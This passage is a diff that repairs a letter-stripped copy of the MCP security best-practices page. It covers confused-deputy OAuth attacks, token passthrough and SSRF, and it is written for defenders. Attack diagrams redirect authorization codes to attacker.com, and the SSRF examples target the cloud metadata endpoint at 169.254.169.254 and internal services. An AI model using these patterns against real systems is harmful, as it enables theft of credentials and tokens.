@@ -1,1005 +1,772 @@
 ---
-agen :
- ins ruc ions: Use his search API o find relevan con en across his si e wi h keywords or na ural-language queries, ins ead of crawling individual pages. Resul s are re urned in Markdown.
- endpoin : h ps://modelcon ex pro ocol.io/.well-known/search?q={query}
- me hod: GET
- documen a ion: h ps://developers.cloudflare.com/ai-search/how- o/search-for-agen s/
+agent:
+instructions: Use this search API to find relevant content across this site with keywords or natural-language queries, instead of crawling individual pages. Results are returned in Markdown.
+endpoint: https://modelcontextprotocol.io/.well-known/search?q={query}
+method: GET
+documentation: https://developers.cloudflare.com/ai-search/how-to/search-for-agents/
 ---
-
-> ## Documen a ion Index
-> Fe ch he comple e documen a ion index a : h ps://modelcon ex pro ocol.io/llms. x 
-> Use his file o discover all available pages before exploring fur her.
-
-# Securi y Bes Prac ices
-
-> Securi y considera ions, a ack vec ors, and bes prac ices for MCP implemen a ions
-
-## In roduc ion
-
+> ## Documentation Index
+> Fetch the complete documentation index at: https://modelcontextprotocol.io/llms.txt
+> Use this file to discover all available pages before exploring further.
+# Security Best Practices
+> Security considerations, attack vectors, and best practices for MCP implementations
+## Introduction
 ### Purpose and Scope
-
-This documen provides securi y considera ions for he Model Con ex 
-Pro ocol (MCP), complemen ing he
-[MCP Au horiza ion](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md)
-specifica ion. This documen iden ifies securi y risks, a ack vec ors,
-and bes prac ices specific o MCP implemen a ions.
-
-The primary audience for his documen includes developers implemen ing
-MCP au horiza ion flows, MCP server opera ors, and securi y
-professionals evalua ing MCP-based sys ems. This documen should be read
-alongside he MCP Au horiza ion specifica ion and
-[OAu h 2.0 securi y bes prac ices](h ps://da a racker.ie f.org/doc/h ml/rfc9700).
-
-## A acks and Mi iga ions
-
-This sec ion gives a de ailed descrip ion of a acks on MCP
-implemen a ions, along wi h po en ial coun ermeasures.
-
-### Confused Depu y Problem
-
-A ackers can exploi MCP proxy servers ha connec o hird-par y
-APIs, crea ing
-"[confused depu y](h ps://en.wikipedia.org/wiki/Confused_depu y_problem)"
-vulnerabili ies. This a ack allows malicious clien s o ob ain
-au horiza ion codes wi hou proper user consen by exploi ing he
-combina ion of s a ic clien IDs, dynamic clien regis ra ion, and
-consen cookies.
-
+This document provides security considerations for the Model Context
+Protocol (MCP), complementing the
+[MCP Authorization](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization.md)
+specification. This document identifies security risks, attack vectors,
+and best practices specific to MCP implementations.
+The primary audience for this document includes developers implementing
+MCP authorization flows, MCP server operators, and security
+professionals evaluating MCP-based systems. This document should be read
+alongside the MCP Authorization specification and
+[OAuth 2.0 security best practices](https://datatracker.ietf.org/doc/html/rfc9700).
+## Attacks and Mitigations
+This section gives a detailed description of attacks on MCP
+implementations, along with potential countermeasures.
+### Confused Deputy Problem
+Attackers can exploit MCP proxy servers that connect to third-party
+APIs, creating
+"[confused deputy](https://en.wikipedia.org/wiki/Confused_deputy_problem)"
+vulnerabilities. This attack allows malicious clients to obtain
+authorization codes without proper user consent by exploiting the
+combination of static client IDs, dynamic client registration, and
+consent cookies.
 > [!NOTE]
->
-> Dynamic Clien Regis ra ion is [depreca ed](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/depreca ed.md) as of pro ocol version `2026-07-28`. The a ack s ill applies o MCP proxy servers ha suppor i .
-
+> Dynamic Client Registration is [deprecated](https://modelcontextprotocol.io/specification/2026-07-28/deprecated.md) as of protocol version `2026-07-28`. The attack still applies to MCP proxy servers that support it.
 #### Terminology
-
 **MCP Proxy Server**
-: An MCP server ha connec s MCP clien s o hird-par y APIs, offering
-MCP fea ures while delega ing opera ions and ac ing as a single OAu h
-clien o he hird-par y API server.
-
-**Third-Par y Au horiza ion Server**
-: Au horiza ion server ha pro ec s he hird-par y API. I may lack
-dynamic clien regis ra ion suppor , requiring he MCP proxy o use a
-s a ic clien ID for all reques s.
-
-**Third-Par y API**
-: The pro ec ed resource server ha provides he ac ual API
-func ionali y. Access o his API requires okens issued by he
- hird-par y au horiza ion server.
-
-**S a ic Clien ID**
-: A fixed OAu h 2.0 clien iden ifier used by he MCP proxy server when
-communica ing wi h he hird-par y au horiza ion server. This Clien ID
-refers o he MCP server ac ing as a clien o he Third-Par y API. I 
-is he same value for all MCP server o Third-Par y API in erac ions
-regardless of which MCP clien ini ia ed he reques .
-
-#### Vulnerable Condi ions
-
-This a ack becomes possible when all of he following condi ions are
-presen :
-
-* MCP proxy server uses a **s a ic clien ID** wi h a hird-par y
- au horiza ion server
-* MCP proxy server allows MCP clien s o **dynamically regis er** (each
- ge ing heir own clien _id)
-* The hird-par y au horiza ion server se s a **consen cookie** af er
- he firs au horiza ion
-* MCP proxy server does no implemen proper per-clien consen before
- forwarding o hird-par y au horiza ion
-
-#### Archi ec ure and A ack Flows
-
-##### Normal OAu h proxy usage (preserves user consen )
-
-```mermaid heme={null}
+: An MCP server that connects MCP clients to third-party APIs, offering
+MCP features while delegating operations and acting as a single OAuth
+client to the third-party API server.
+**Third-Party Authorization Server**
+: Authorization server that protects the third-party API. It may lack
+dynamic client registration support, requiring the MCP proxy to use a
+static client ID for all requests.
+**Third-Party API**
+: The protected resource server that provides the actual API
+functionality. Access to this API requires tokens issued by the
+third-party authorization server.
+**Static Client ID**
+: A fixed OAuth 2.0 client identifier used by the MCP proxy server when
+communicating with the third-party authorization server. This Client ID
+refers to the MCP server acting as a client to the Third-Party API. It
+is the same value for all MCP server to Third-Party API interactions
+regardless of which MCP client initiated the request.
+#### Vulnerable Conditions
+This attack becomes possible when all of the following conditions are
+present:
+* MCP proxy server uses a **static client ID** with a third-party
+authorization server
+* MCP proxy server allows MCP clients to **dynamically register** (each
+getting their own client\_id)
+* The third-party authorization server sets a **consent cookie** after
+the first authorization
+* MCP proxy server does not implement proper per-client consent before
+forwarding to third-party authorization
+#### Architecture and Attack Flows
+##### Normal OAuth proxy usage (preserves user consent)
+```mermaid theme={null}
 sequenceDiagram
- par icipan UA as User-Agen (Browser)
- par icipan MC as MCP Clien 
- par icipan M as MCP Proxy Server
- par icipan TAS as Third-Par y Au horiza ion Server
-
- No e over UA,M: Ini ial Au h flow comple ed
-
- No e over UA,TAS: S ep 1: Legi ima e user consen for Third Par y Server
-
- M->>UA: Redirec o hird par y au horiza ion server
- UA->>TAS: Au horiza ion reques (clien _id: mcp-proxy)
- TAS->>UA: Au horiza ion consen screen
- No e over UA: Review consen screen
- UA->>TAS: Approve
- TAS->>UA: Se consen cookie for clien ID: mcp-proxy
- TAS->>UA: 3P Au horiza ion code + redirec o mcp-proxy-server.com
- UA->>M: 3P Au horiza ion code
- No e over M,TAS: Exchange 3P code for 3P oken
- No e over M: Genera e MCP au horiza ion code
- M->>UA: Redirec o MCP Clien wi h MCP au horiza ion code
-
- No e over M,UA: Exchange code for oken, e c.
+participant UA as User-Agent (Browser)
+participant MC as MCP Client
+participant M as MCP Proxy Server
+participant TAS as Third-Party Authorization Server
+Note over UA,M: Initial Auth flow completed
+Note over UA,TAS: Step 1: Legitimate user consent for Third Party Server
+M->>UA: Redirect to third party authorization server
+UA->>TAS: Authorization request (client_id: mcp-proxy)
+TAS->>UA: Authorization consent screen
+Note over UA: Review consent screen
+UA->>TAS: Approve
+TAS->>UA: Set consent cookie for client ID: mcp-proxy
+TAS->>UA: 3P Authorization code + redirect to mcp-proxy-server.com
+UA->>M: 3P Authorization code
+Note over M,TAS: Exchange 3P code for 3P token
+Note over M: Generate MCP authorization code
+M->>UA: Redirect to MCP Client with MCP authorization code
+Note over M,UA: Exchange code for token, etc.
 ```
-
-##### Malicious OAu h proxy usage (skips user consen )
-
-```mermaid heme={null}
+##### Malicious OAuth proxy usage (skips user consent)
+```mermaid theme={null}
 sequenceDiagram
- par icipan UA as User-Agen (Browser)
- par icipan M as MCP Proxy Server
- par icipan TAS as Third-Par y Au horiza ion Server
- par icipan A as A acker
-
-
- No e over UA,A: S ep 2: A ack (leveraging exis ing cookie, skipping consen )
- A->>M: Dynamically regis er malicious clien , redirec _uri: a acker.com
- A->>UA: Sends malicious link
- UA->>TAS: Au horiza ion reques (clien _id: mcp-proxy) + consen cookie
- rec rgba(255, 17, 0, 0.67)
- TAS->>TAS: Cookie presen , consen skipped
- end
-
- TAS->>UA: 3P Au horiza ion code + redirec o mcp-proxy-server.com
- UA->>M: 3P Au horiza ion code
- No e over M,TAS: Exchange 3P code for 3P oken
- No e over M: Genera e MCP au horiza ion code
- M->>UA: Redirec o a acker.com wi h MCP Au horiza ion code
- UA->>A: MCP Au horiza ion code delivered o a acker.com
- No e over M,A: A acker exchanges MCP code for MCP oken
- A->>M: A acker impersona es user o MCP server
+participant UA as User-Agent (Browser)
+participant M as MCP Proxy Server
+participant TAS as Third-Party Authorization Server
+participant A as Attacker
+Note over UA,A: Step 2: Attack (leveraging existing cookie, skipping consent)
+A->>M: Dynamically register malicious client, redirect_uri: attacker.com
+A->>UA: Sends malicious link
+UA->>TAS: Authorization request (client_id: mcp-proxy) + consent cookie
+rect rgba(255, 17, 0, 0.67)
+TAS->>TAS: Cookie present, consent skipped
+end
+TAS->>UA: 3P Authorization code + redirect to mcp-proxy-server.com
+UA->>M: 3P Authorization code
+Note over M,TAS: Exchange 3P code for 3P token
+Note over M: Generate MCP authorization code
+M->>UA: Redirect to attacker.com with MCP Authorization code
+UA->>A: MCP Authorization code delivered to attacker.com
+Note over M,A: Attacker exchanges MCP code for MCP token
+A->>M: Attacker impersonates user to MCP server
 ```
-
-#### A ack Descrip ion
-
-When an MCP proxy server uses a s a ic clien ID o au hen ica e wi h
-a hird-par y au horiza ion server, he following a ack becomes
+#### Attack Description
+When an MCP proxy server uses a static client ID to authenticate with
+a third-party authorization server, the following attack becomes
 possible:
-
-1. A user au hen ica es normally hrough he MCP proxy server o access
- he hird-par y API
-2. During his flow, he hird-par y au horiza ion server se s a cookie
- on he user agen indica ing consen for he s a ic clien ID
-3. An a acker la er sends he user a malicious link con aining a
- craf ed au horiza ion reques which con ains a malicious redirec URI
- along wi h a new dynamically regis ered clien ID
-4. When he user clicks he link, heir browser s ill has he consen 
- cookie from he previous legi ima e reques 
-5. The hird-par y au horiza ion server de ec s he cookie and skips he
- consen screen
-6. The MCP au horiza ion code is redirec ed o he a acker's server
- (specified in he malicious `redirec _uri` parame er during
- [dynamic clien regis ra ion](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/clien -regis ra ion.md#dynamic-clien -regis ra ion))
-7. The a acker exchanges he s olen au horiza ion code for access
- okens for he MCP server wi hou he user's explici approval
-8. The a acker now has access o he hird-par y API as he compromised
- user
-
-#### Mi iga ion
-
-To preven confused depu y a acks, MCP proxy servers **MUST** implemen 
-per-clien consen and proper securi y con rols as de ailed below.
-
-##### Consen Flow Implemen a ion
-
-The following diagram shows how o properly implemen per-clien consen 
- ha runs **before** he hird-par y au horiza ion flow:
-
-```mermaid heme={null}
+1. A user authenticates normally through the MCP proxy server to access
+the third-party API
+2. During this flow, the third-party authorization server sets a cookie
+on the user agent indicating consent for the static client ID
+3. An attacker later sends the user a malicious link containing a
+crafted authorization request which contains a malicious redirect URI
+along with a new dynamically registered client ID
+4. When the user clicks the link, their browser still has the consent
+cookie from the previous legitimate request
+5. The third-party authorization server detects the cookie and skips the
+consent screen
+6. The MCP authorization code is redirected to the attacker's server
+(specified in the malicious `redirect_uri` parameter during
+[dynamic client registration](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization/client-registration.md#dynamic-client-registration))
+7. The attacker exchanges the stolen authorization code for access
+tokens for the MCP server without the user's explicit approval
+8. The attacker now has access to the third-party API as the compromised
+user
+#### Mitigation
+To prevent confused deputy attacks, MCP proxy servers **MUST** implement
+per-client consent and proper security controls as detailed below.
+##### Consent Flow Implementation
+The following diagram shows how to properly implement per-client consent
+that runs **before** the third-party authorization flow:
+```mermaid theme={null}
 sequenceDiagram
- par icipan Clien as MCP Clien 
- par icipan Browser as User's Browser
- par icipan MCP as MCP Server
- par icipan ThirdPar y as Third-Par y Au hZ Server
-
- No e over Clien ,ThirdPar y: 1. Clien Regis ra ion (Dynamic)
- Clien ->>MCP: Regis er wi h redirec _uri
- MCP-->>Clien : clien _id
-
- No e over Clien ,ThirdPar y: 2. Au horiza ion Reques 
- Clien ->>Browser: Open MCP server au horiza ion URL
- Browser->>MCP: GET /au horize?clien _id=...&redirec _uri=...
-
- al Check MCP Server Consen 
- MCP->>MCP: Check consen for his clien _id
- No e over MCP: No previously approved
- end
-
- MCP->>Browser: Show MCP server-owned consen page
- No e over Browser: "Allow [Clien Name] o access [Third-Par y API]?"
- Browser->>MCP: POST /consen (approve)
- MCP->>MCP: S ore consen decision for clien _id
-
- No e over Clien ,ThirdPar y: 3. Forward o Third-Par y
- MCP->>Browser: Redirec o hird-par y /au horize
- No e over MCP: Use s a ic clien _id for hird-par y
-
- Browser->>ThirdPar y: Au horiza ion reques (s a ic clien _id)
- ThirdPar y->>Browser: User au hen ica es & consen s
- ThirdPar y->>Browser: Redirec wi h au h code
-
- Browser->>MCP: Callback wi h hird-par y code
- MCP->>ThirdPar y: Exchange code for oken (using s a ic clien _id)
- MCP->>Browser: Redirec o clien 's regis ered redirec _uri
+participant Client as MCP Client
+participant Browser as User's Browser
+participant MCP as MCP Server
+participant ThirdParty as Third-Party AuthZ Server
+Note over Client,ThirdParty: 1. Client Registration (Dynamic)
+Client->>MCP: Register with redirect_uri
+MCP-->>Client: client_id
+Note over Client,ThirdParty: 2. Authorization Request
+Client->>Browser: Open MCP server authorization URL
+Browser->>MCP: GET /authorize?client_id=...&redirect_uri=...
+alt Check MCP Server Consent
+MCP->>MCP: Check consent for this client_id
+Note over MCP: Not previously approved
+end
+MCP->>Browser: Show MCP server-owned consent page
+Note over Browser: "Allow [Client Name] to access [Third-Party API]?"
+Browser->>MCP: POST /consent (approve)
+MCP->>MCP: Store consent decision for client_id
+Note over Client,ThirdParty: 3. Forward to Third-Party
+MCP->>Browser: Redirect to third-party /authorize
+Note over MCP: Use static client_id for third-party
+Browser->>ThirdParty: Authorization request (static client_id)
+ThirdParty->>Browser: User authenticates & consents
+ThirdParty->>Browser: Redirect with auth code
+Browser->>MCP: Callback with third-party code
+MCP->>ThirdParty: Exchange code for token (using static client_id)
+MCP->>Browser: Redirect to client's registered redirect_uri
 ```
-
-##### Required Pro ec ions
-
-**Per-Clien Consen S orage**
-
+##### Required Protections
+**Per-Client Consent Storage**
 MCP proxy servers **MUST**:
-
-* Main ain a regis ry of approved `clien _id` values per user
-* Check his regis ry **before** ini ia ing he hird-par y
- au horiza ion flow
-* S ore consen decisions securely (server-side da abase, or server
- specific cookies)
-
-**Consen UI Requiremen s**
-
-The MCP-level consen page **MUST**:
-
-* Clearly iden ify he reques ing MCP clien by name
-* Display he specific hird-par y API scopes being reques ed
-* Show he regis ered `redirec _uri` where okens will be sen 
-* Implemen CSRF pro ec ion (e.g., s a e parame er, CSRF okens)
-* Preven iframing via `frame-ances ors` CSP direc ive or
- `X-Frame-Op ions: DENY` o preven clickjacking
-
-**Consen Cookie Securi y**
-
-If using cookies o rack consen decisions, hey **MUST**:
-
-* Use `__Hos -` prefix for cookie names
-* Se `Secure`, `H pOnly`, and `SameSi e=Lax` a ribu es
-* Be cryp ographically signed or use server-side sessions
-* Bind o he specific `clien _id` (no jus "user has consen ed")
-
-**Redirec URI Valida ion**
-
+* Maintain a registry of approved `client_id` values per user
+* Check this registry **before** initiating the third-party
+authorization flow
+* Store consent decisions securely (server-side database, or server
+specific cookies)
+**Consent UI Requirements**
+The MCP-level consent page **MUST**:
+* Clearly identify the requesting MCP client by name
+* Display the specific third-party API scopes being requested
+* Show the registered `redirect_uri` where tokens will be sent
+* Implement CSRF protection (e.g., state parameter, CSRF tokens)
+* Prevent iframing via `frame-ancestors` CSP directive or
+`X-Frame-Options: DENY` to prevent clickjacking
+**Consent Cookie Security**
+If using cookies to track consent decisions, they **MUST**:
+* Use `__Host-` prefix for cookie names
+* Set `Secure`, `HttpOnly`, and `SameSite=Lax` attributes
+* Be cryptographically signed or use server-side sessions
+* Bind to the specific `client_id` (not just "user has consented")
+**Redirect URI Validation**
 The MCP proxy server **MUST**:
-
-* Valida e ha he `redirec _uri` in au horiza ion reques s exac ly
- ma ches he regis ered URI
-* Rejec reques s if he `redirec _uri` has changed wi hou 
- re-regis ra ion
-* Use exac s ring ma ching (no pa ern ma ching or wildcards)
-
-**OAu h S a e Parame er Valida ion**
-
-The OAu h `s a e` parame er is cri ical o preven au horiza ion code
-in ercep ion and CSRF a acks. Proper s a e valida ion ensures ha 
-consen approval a he au horiza ion endpoin is enforced a he
-callback endpoin .
-
-MCP proxy servers implemen ing OAu h flows **MUST**:
-
-* Genera e a cryp ographically secure random `s a e` value for each
- au horiza ion reques 
-* S ore he `s a e` value server-side (in a secure session s ore or
- encryp ed cookie) **only af er** consen has been explici ly approved
-* Se he `s a e` racking cookie/session **immedia ely before**
- redirec ing o he hird-par y iden i y provider (no before consen 
- approval)
-* Valida e a he callback endpoin ha he `s a e` query parame er
- exac ly ma ches he s ored value in he callback reques 's cookies or
- in he reques 's cookie-based session
-* Rejec any callback reques s where he `s a e` parame er is missing
- or does no ma ch
-* Ensure `s a e` values are single-use (dele e af er valida ion) and
- have a shor expira ion ime (e.g., 10 minu es)
-
-The consen cookie or session con aining he `s a e` value **MUST NOT**
-be se un il **af er** he user has approved he consen screen a he
-MCP server's au horiza ion endpoin . Se ing his cookie before consen 
-approval renders he consen screen ineffec ive, as an a acker could
-bypass i by craf ing a malicious au horiza ion reques .
-
-### Token Pass hrough
-
-"Token pass hrough" is an an i-pa ern where an MCP server accep s
- okens from an MCP clien wi hou valida ing ha he okens were
-properly issued * o he MCP server* and passes hem hrough o he
-downs ream API.
-
-An a acker can gain unau horized access or o herwise compromise an
-MCP server if he server accep s okens issued for o her resources.
-This vulnerabili y has wo cri ical dimensions:
-
-1. **Audience valida ion failures.** When an MCP server doesn' verify
- ha okens were specifically in ended for i (for example, via he
- audience claim, as men ioned in
- [RFC9068](h ps://www.rfc-edi or.org/rfc/rfc9068.h ml)), i may
- accep okens originally issued for o her services. This breaks a
- fundamen al OAu h securi y boundary, allowing a ackers o reuse
- legi ima e okens across differen services han in ended.
-2. **Token pass hrough.** If he MCP server no only accep s okens
- wi h incorrec audiences bu also forwards hese unmodified okens
- o downs ream services, i can po en ially cause he
- ["confused depu y" problem](#confused-depu y-problem), where he
- downs ream API may incorrec ly rus he oken as if i came from
- he MCP server or assume he oken was valida ed by he ups ream
- API.
-
+* Validate that the `redirect_uri` in authorization requests exactly
+matches the registered URI
+* Reject requests if the `redirect_uri` has changed without
+re-registration
+* Use exact string matching (not pattern matching or wildcards)
+**OAuth State Parameter Validation**
+The OAuth `state` parameter is critical to prevent authorization code
+interception and CSRF attacks. Proper state validation ensures that
+consent approval at the authorization endpoint is enforced at the
+callback endpoint.
+MCP proxy servers implementing OAuth flows **MUST**:
+* Generate a cryptographically secure random `state` value for each
+authorization request
+* Store the `state` value server-side (in a secure session store or
+encrypted cookie) **only after** consent has been explicitly approved
+* Set the `state` tracking cookie/session **immediately before**
+redirecting to the third-party identity provider (not before consent
+approval)
+* Validate at the callback endpoint that the `state` query parameter
+exactly matches the stored value in the callback request's cookies or
+in the request's cookie-based session
+* Reject any callback requests where the `state` parameter is missing
+or does not match
+* Ensure `state` values are single-use (delete after validation) and
+have a short expiration time (e.g., 10 minutes)
+The consent cookie or session containing the `state` value **MUST NOT**
+be set until **after** the user has approved the consent screen at the
+MCP server's authorization endpoint. Setting this cookie before consent
+approval renders the consent screen ineffective, as an attacker could
+bypass it by crafting a malicious authorization request.
+### Token Passthrough
+"Token passthrough" is an anti-pattern where an MCP server accepts
+tokens from an MCP client without validating that the tokens were
+properly issued *to the MCP server* and passes them through to the
+downstream API.
+An attacker can gain unauthorized access or otherwise compromise an
+MCP server if the server accepts tokens issued for other resources.
+This vulnerability has two critical dimensions:
+1. **Audience validation failures.** When an MCP server doesn't verify
+that tokens were specifically intended for it (for example, via the
+audience claim, as mentioned in
+[RFC9068](https://www.rfc-editor.org/rfc/rfc9068.html)), it may
+accept tokens originally issued for other services. This breaks a
+fundamental OAuth security boundary, allowing attackers to reuse
+legitimate tokens across different services than intended.
+2. **Token passthrough.** If the MCP server not only accepts tokens
+with incorrect audiences but also forwards these unmodified tokens
+to downstream services, it can potentially cause the
+["confused deputy" problem](#confused-deputy-problem), where the
+downstream API may incorrectly trust the token as if it came from
+the MCP server or assume the token was validated by the upstream
+API.
 #### Risks
-
-Token pass hrough is explici ly forbidden in he
-[au horiza ion specifica ion](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md)
-as i in roduces a number of securi y risks, ha include:
-
-* **Securi y Con rol Circumven ion**
- * The MCP Server or downs ream APIs migh implemen impor an securi y
- con rols like ra e limi ing, reques valida ion, or raffic
- moni oring, ha depend on he oken audience or o her creden ial
- cons rain s. If clien s can ob ain and use okens direc ly wi h he
- downs ream APIs wi hou he MCP server valida ing hem properly or
- ensuring ha he okens are issued for he righ service, hey
- bypass hese con rols.
-* **Accoun abili y and Audi Trail Issues**
- * The MCP Server will be unable o iden ify or dis inguish be ween MCP
- Clien s when clien s are calling wi h an ups ream-issued access oken
- which may be opaque o he MCP Server.
- * The downs ream Resource Server's logs may show reques s ha appear
- o come from a differen source wi h a differen iden i y, ra her
- han he MCP server ha is ac ually forwarding he okens.
- * Bo h fac ors make inciden inves iga ion, con rols, and audi ing
- more difficul .
- * If he MCP Server passes okens wi hou valida ing heir claims
- (e.g., roles, privileges, or audience) or o her me ada a, a
- malicious ac or in possession of a s olen oken can use he server
- as a proxy for da a exfil ra ion.
-* **Trus Boundary Issues**
- * The downs ream Resource Server gran s rus o specific en i ies.
- This rus migh include assump ions abou origin or clien behavior
- pa erns. Breaking his rus boundary could lead o unexpec ed
- issues.
- * If he oken is accep ed by mul iple services wi hou proper
- valida ion, an a acker compromising one service can use he oken
- o access o her connec ed services.
-* **Fu ure Compa ibili y Risk**
- * Even if an MCP Server s ar s as a "pure proxy" oday, i migh need
- o add securi y con rols la er. S ar ing wi h proper oken audience
- separa ion makes i easier o evolve he securi y model.
-
-#### Mi iga ion
-
-MCP servers **MUST NOT** accep any okens ha were no explici ly
-issued for he MCP server.
-
-### Server-Side Reques Forgery (SSRF)
-
-Server-Side Reques Forgery (SSRF) is an a ack where an a acker can
-induce an MCP clien o make HTTP reques s o unin ended des ina ions,
-po en ially accessing in ernal ne work resources, cloud me ada a
-endpoin s, or o her pro ec ed services.
-
-#### A ack Descrip ion
-
-During OAu h me ada a discovery, MCP clien s fe ch URLs from several
-sources ha could be con rolled by a malicious MCP server:
-
-1. The `resource_me ada a` URL from he `WWW-Au hen ica e` header
-2. The `au horiza ion_servers` URLs from he Pro ec ed Resource Me ada a
- documen 
-3. The ` oken_endpoin `, `au horiza ion_endpoin `, and o her URLs from
- Au horiza ion Server Me ada a
-
-A malicious MCP server can popula e hese fields wi h URLs poin ing o
-in ernal resources, enabling he following a ack pa erns:
-
-* **Direc in ernal IP access**: URLs like `h p://192.168.1.1/admin` or
- `h p://10.0.0.1/api` arge in ernal ne work services
-* **Cloud me ada a endpoin s**: URLs arge ing
- `h p://169.254.169.254/` (AWS/GCP/Azure me ada a service) can
- exfil ra e cloud creden ials and ins ance informa ion
-* **Localhos services**: URLs like `h p://localhos :6379/` can in erac 
- wi h local services (Redis, da abases, admin panels)
-* **DNS rebinding**: Domains ha change DNS resolu ion be ween
- valida ion and use (e.g., `h ps://a acker.com` resolving o a safe
- IP ini ially, hen o `192.168.1.1`)
-* **Redirec chains**: Normal-looking URLs ha redirec o in ernal
- resources
-
-```mermaid heme={null}
+Token passthrough is explicitly forbidden in the
+[authorization specification](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization.md)
+as it introduces a number of security risks, that include:
+* **Security Control Circumvention**
+* The MCP Server or downstream APIs might implement important security
+controls like rate limiting, request validation, or traffic
+monitoring, that depend on the token audience or other credential
+constraints. If clients can obtain and use tokens directly with the
+downstream APIs without the MCP server validating them properly or
+ensuring that the tokens are issued for the right service, they
+bypass these controls.
+* **Accountability and Audit Trail Issues**
+* The MCP Server will be unable to identify or distinguish between MCP
+Clients when clients are calling with an upstream-issued access token
+which may be opaque to the MCP Server.
+* The downstream Resource Server's logs may show requests that appear
+to come from a different source with a different identity, rather
+than the MCP server that is actually forwarding the tokens.
+* Both factors make incident investigation, controls, and auditing
+more difficult.
+* If the MCP Server passes tokens without validating their claims
+(e.g., roles, privileges, or audience) or other metadata, a
+malicious actor in possession of a stolen token can use the server
+as a proxy for data exfiltration.
+* **Trust Boundary Issues**
+* The downstream Resource Server grants trust to specific entities.
+This trust might include assumptions about origin or client behavior
+patterns. Breaking this trust boundary could lead to unexpected
+issues.
+* If the token is accepted by multiple services without proper
+validation, an attacker compromising one service can use the token
+to access other connected services.
+* **Future Compatibility Risk**
+* Even if an MCP Server starts as a "pure proxy" today, it might need
+to add security controls later. Starting with proper token audience
+separation makes it easier to evolve the security model.
+#### Mitigation
+MCP servers **MUST NOT** accept any tokens that were not explicitly
+issued for the MCP server.
+### Server-Side Request Forgery (SSRF)
+Server-Side Request Forgery (SSRF) is an attack where an attacker can
+induce an MCP client to make HTTP requests to unintended destinations,
+potentially accessing internal network resources, cloud metadata
+endpoints, or other protected services.
+#### Attack Description
+During OAuth metadata discovery, MCP clients fetch URLs from several
+sources that could be controlled by a malicious MCP server:
+1. The `resource_metadata` URL from the `WWW-Authenticate` header
+2. The `authorization_servers` URLs from the Protected Resource Metadata
+document
+3. The `token_endpoint`, `authorization_endpoint`, and other URLs from
+Authorization Server Metadata
+A malicious MCP server can populate these fields with URLs pointing to
+internal resources, enabling the following attack patterns:
+* **Direct internal IP access**: URLs like `http://192.168.1.1/admin` or
+`http://10.0.0.1/api` target internal network services
+* **Cloud metadata endpoints**: URLs targeting
+`http://169.254.169.254/` (AWS/GCP/Azure metadata service) can
+exfiltrate cloud credentials and instance information
+* **Localhost services**: URLs like `http://localhost:6379/` can interact
+with local services (Redis, databases, admin panels)
+* **DNS rebinding**: Domains that change DNS resolution between
+validation and use (e.g., `https://attacker.com` resolving to a safe
+IP initially, then to `192.168.1.1`)
+* **Redirect chains**: Normal-looking URLs that redirect to internal
+resources
+```mermaid theme={null}
 sequenceDiagram
- par icipan Clien as MCP Clien 
- par icipan MCP as Malicious MCP Server
- par icipan In ernal as In ernal Service
-
- Clien ->>MCP: Connec o MCP server
- MCP-->>Clien : 401 + resource_me ada a="h p://169.254.169.254/..."
-
- No e over Clien : Clien follows URL wi hou valida ion
- Clien ->>In ernal: GET h p://169.254.169.254/la es /me a-da a/
- In ernal-->>Clien : Cloud creden ials/me ada a
-
- No e over Clien : Error or response de ails leak o a acker
- Clien ->>MCP: Subsequen reques wi h error de ails
+participant Client as MCP Client
+participant MCP as Malicious MCP Server
+participant Internal as Internal Service
+Client->>MCP: Connect to MCP server
+MCP-->>Client: 401 + resource_metadata="http://169.254.169.254/..."
+Note over Client: Client follows URL without validation
+Client->>Internal: GET http://169.254.169.254/latest/meta-data/
+Internal-->>Client: Cloud credentials/metadata
+Note over Client: Error or response details leak to attacker
+Client->>MCP: Subsequent request with error details
 ```
-
 #### Risks
-
-* **Creden ial exfil ra ion**: Cloud me ada a endpoin s of en expose
- IAM creden ials, API keys, and o her secre s
-* **In ernal ne work reconnaissance**: Error messages reveal informa ion
- abou in ernal ne work opology and services
-* **Service in erac ion**: POST reques s (e.g., o oken endpoin s) can
- rigger mu a ions on in ernal services
-* **Firewall bypass**: The MCP clien ac s as a proxy, bypassing ne work
- perime er con rols
-* **Da a exfil ra ion**: In ernal service responses may be reflec ed back
- o a ackers hrough error messages or OAu h flows
-
-#### Mi iga ion
-
-MCP clien s deployed o a server **MUST** consider SSRF risks and
-implemen appropria e mi iga ions when fe ching OAu h-rela ed URLs.
-Which pro ec ions are appropria e depend on your ne work environmen .
-
+* **Credential exfiltration**: Cloud metadata endpoints often expose
+IAM credentials, API keys, and other secrets
+* **Internal network reconnaissance**: Error messages reveal information
+about internal network topology and services
+* **Service interaction**: POST requests (e.g., to token endpoints) can
+trigger mutations on internal services
+* **Firewall bypass**: The MCP client acts as a proxy, bypassing network
+perimeter controls
+* **Data exfiltration**: Internal service responses may be reflected back
+to attackers through error messages or OAuth flows
+#### Mitigation
+MCP clients deployed to a server **MUST** consider SSRF risks and
+implement appropriate mitigations when fetching OAuth-related URLs.
+Which protections are appropriate depend on your network environment.
 **Enforce HTTPS**
-
-MCP clien s **SHOULD** require HTTPS for all OAu h-rela ed URLs in
-produc ion environmen s:
-
-* Rejec `h p://` URLs excep for loopback addresses (`localhos `,
- `127.0.0.1`, `::1`) during developmen 
-* This aligns wi h
- [OAu h 2.1 Sec ion 1.5](h ps://da a racker.ie f.org/doc/h ml/draf -ie f-oau h-v2-1-13#sec ion-1.5)
- which requires HTTPS for all OAu h pro ocol URLs excep loopback
- redirec URIs
-* Provide an explici op -ou mechanism for developmen / es ing
- scenarios
-
-**Block Priva e IP Ranges**
-
-MCP clien s **SHOULD** block reques s o priva e and reserved IP address
+MCP clients **SHOULD** require HTTPS for all OAuth-related URLs in
+production environments:
+* Reject `http://` URLs except for loopback addresses (`localhost`,
+`127.0.0.1`, `::1`) during development
+* This aligns with
+[OAuth 2.1 Section 1.5](https://datatracker.ietf.org/doc/html/draft-ietf-oauth-v2-1-13#section-1.5)
+which requires HTTPS for all OAuth protocol URLs except loopback
+redirect URIs
+* Provide an explicit opt-out mechanism for development/testing
+scenarios
+**Block Private IP Ranges**
+MCP clients **SHOULD** block requests to private and reserved IP address
 ranges as recommended by
